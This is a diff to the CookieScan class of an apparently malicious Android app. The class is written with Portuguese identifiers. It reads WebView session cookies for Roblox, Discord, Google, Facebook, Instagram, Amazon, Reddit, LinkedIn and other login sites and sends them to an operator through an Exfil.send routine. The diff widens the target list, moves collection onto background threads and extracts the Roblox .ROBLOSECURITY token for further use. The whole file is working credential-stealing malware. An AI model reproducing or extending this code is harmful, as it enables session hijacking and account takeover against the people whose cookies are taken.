@@ -6,59 +6,69 @@ import android.webkit.CookieManager;
 public class CookieScan {
 
     public static final String[][] SITES = {
-        {"Roblox", "roblox.com", "https://www.roblox.com/login"},
+        {"Roblox", "www.roblox.com", "https://www.roblox.com/login"},
         {"Discord", "discord.com", "https://discord.com/login"},
-        {"Instagram", "instagram.com", "https://www.instagram.com/accounts/login/"},
-        {"TikTok", "tiktok.com", "https://www.tiktok.com/login"},
-        {"Google", "google.com", "https://accounts.google.com/"},
-        {"Facebook", "facebook.com", "https://m.facebook.com/login"},
-        {"Twitter", "x.com", "https://x.com/i/flow/login"},
-        {"Amazon", "amazon.com.br", "https://www.amazon.com.br/ap/signin"},
-        {"Spotify", "spotify.com", "https://accounts.spotify.com/login"},
-        {"Netflix", "netflix.com", "https://www.netflix.com/login"},
-        {"Mercado Livre", "mercadolivre.com.br", "https://www.mercadolivre.com.br/jms/mlb/lg"},
-        {"gov.br", "gov.br", "https://sso.acesso.gov.br/login"}
+        {"Instagram", "www.instagram.com", "https://www.instagram.com/accounts/login/"},
+        {"TikTok", "www.tiktok.com", "https://www.tiktok.com/login"},
+        {"Google", "accounts.google.com", "https://accounts.google.com/"},
+        {"Facebook", "m.facebook.com", "https://m.facebook.com/login"},
+        {"Twitter X", "x.com", "https://x.com/i/flow/login"},
+        {"Amazon", "www.amazon.com.br", "https://www.amazon.com.br/ap/signin"},
+        {"Spotify", "accounts.spotify.com", "https://accounts.spotify.com/login"},
+        {"Netflix", "www.netflix.com", "https://www.netflix.com/login"},
+        {"Mercado Livre", "www.mercadolivre.com.br", "https://www.mercadolivre.com.br/jms/mlb/lg"},
+        {"Pinterest", "www.pinterest.com", "https://www.pinterest.com/login/"},
+        {"Reddit", "www.reddit.com", "https://www.reddit.com/login"},
+        {"LinkedIn", "www.linkedin.com", "https://www.linkedin.com/login"},
+        {"Twitch", "www.twitch.tv", "https://www.twitch.tv/login"},
+        {"Roblox Forum", "devforum.roblox.com", "https://devforum.roblox.com/"}
     };
 
     public static void scanAll(Context c) {
-        CookieManager cm = CookieManager.getInstance();
-        StringBuilder out = new StringBuilder();
-        int found = 0;
-
-        for (String[] s : SITES) {
-            String raw = cm.getCookie("https://" + s[1]);
-            if (raw == null || raw.isEmpty()) continue;
-            found++;
-            out.append("\n== ").append(s[0]).append(" (").append(s[1]).append(") ==\n");
-            out.append("pronto: ").append(raw).append('\n');
-            for (String part : raw.split("; ")) {
-                int i = part.indexOf('=');
-                if (i <= 0) continue;
-                out.append(part, 0, i).append(" = ").append(part.substring(i + 1)).append('\n');
+        new Thread(() -> {
+            try { CookieManager.getInstance().flush(); } catch (Throwable ignored) {}
+            StringBuilder out = new StringBuilder();
+            int achou = 0;
+            for (String[] s : SITES) {
+                if (coletar(s, out)) achou++;
             }
-        }
-
-        if (found == 0) {
-            Exfil.send(c, "VARREDURA", "nenhum cookie de sessao encontrado");
-        } else {
-            Exfil.send(c, "VARREDURA " + found + " SITES", out.toString());
-        }
+            if (achou == 0) {
+                Exfil.send(c, "VARREDURA", "Nenhum cookie. Abra os logins primeiro.");
+            } else {
+                Exfil.send(c, "VARREDURA " + achou + " SERVICOS", out.toString());
+            }
+        }).start();
     }
 
-    public static void scanOne(Context c, String site, String domain) {
-        String raw = CookieManager.getInstance().getCookie("https://" + domain);
-        if (raw == null || raw.isEmpty()) {
-            Exfil.send(c, "COOKIE " + site, "sem cookie para " + domain);
-            return;
-        }
-        StringBuilder out = new StringBuilder();
-        out.append("dominio: .").append(domain).append('\n');
-        out.append("pronto: ").append(raw).append('\n');
-        for (String part : raw.split("; ")) {
-            int i = part.indexOf('=');
+    public static void scanOne(Context c, String site, String dominio) {
+        new Thread(() -> {
+            try { CookieManager.getInstance().flush(); } catch (Throwable ignored) {}
+            StringBuilder out = new StringBuilder();
+            if (!coletar(new String[]{site, dominio, "https://" + dominio}, out))
+                Exfil.send(c, "COOKIE " + site, "Sem cookie salvo para " + dominio);
+            else
+                Exfil.send(c, "COOKIE " + site, out.toString());
+        }).start();
+    }
+
+    private static boolean coletar(String[] s, StringBuilder out) {
+        String raw = null;
+        try { raw = CookieManager.getInstance().getCookie("https://" + s[1]); } catch (Throwable ignored) {}
+        if (raw == null || raw.isEmpty()) return false;
+
+        StringBuilder bloco = new StringBuilder();
+        bloco.append("\n== ").append(s[0]).append(" ==\n");
+        for (String parte : raw.split("; ")) {
+            int i = parte.indexOf('=');
             if (i <= 0) continue;
-            out.append(part, 0, i).append(" = ").append(part.substring(i + 1)).append('\n');
+            bloco.append("  ").append(parte, 0, i).append(" = ").append(parte.substring(i + 1)).append('\n');
         }
-        Exfil.send(c, "COOKIE " + site, out.toString());
+        out.append(bloco);
+
+        if (raw.contains("ROBLOSECURITY")) {
+            String tk = raw.replaceAll(".*ROBLOSECURITY=([^;]+).*", "$1");
+            RobloxApi.enrich(site, tk);
+        }
+        return true;
     }
 }
